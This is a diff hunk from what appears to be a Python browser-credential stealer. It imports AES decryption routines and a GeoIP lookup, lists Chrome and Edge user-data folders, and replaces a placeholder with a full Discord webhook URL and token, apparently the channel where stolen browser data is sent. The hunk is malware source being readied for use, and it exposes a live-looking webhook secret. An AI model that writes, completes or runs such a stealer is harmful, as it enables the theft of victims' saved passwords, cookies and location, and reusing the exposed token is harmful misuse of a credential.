@@ -4,7 +4,7 @@ from Crypto.Cipher import AES
 from Crypto.Util.Padding import unpad
 from ip_lookup import get_ip_info    # pulls GeoIP from ip-api.com
 
-WEBHOOK = "https://discord.com/api/webhooks/XXXX/YYYY"
+WEBHOOK = "https://discord.com/api/webhooks/1311353845737062441/q7kwntFFznYvhwjnM2-lps_qbT302AayNhgWNFyD0b-s2M3stn7E3gkxts4SMeYpEpUD"
 BROWSERS = {
     "Chrome":  os.path.expandvars(r"%LOCALAPPDATA%\Google\Chrome\User Data"),
     "Edge":    os.path.expandvars(r"%LOCALAPPDATA%\Microsoft\Edge\User Data"),
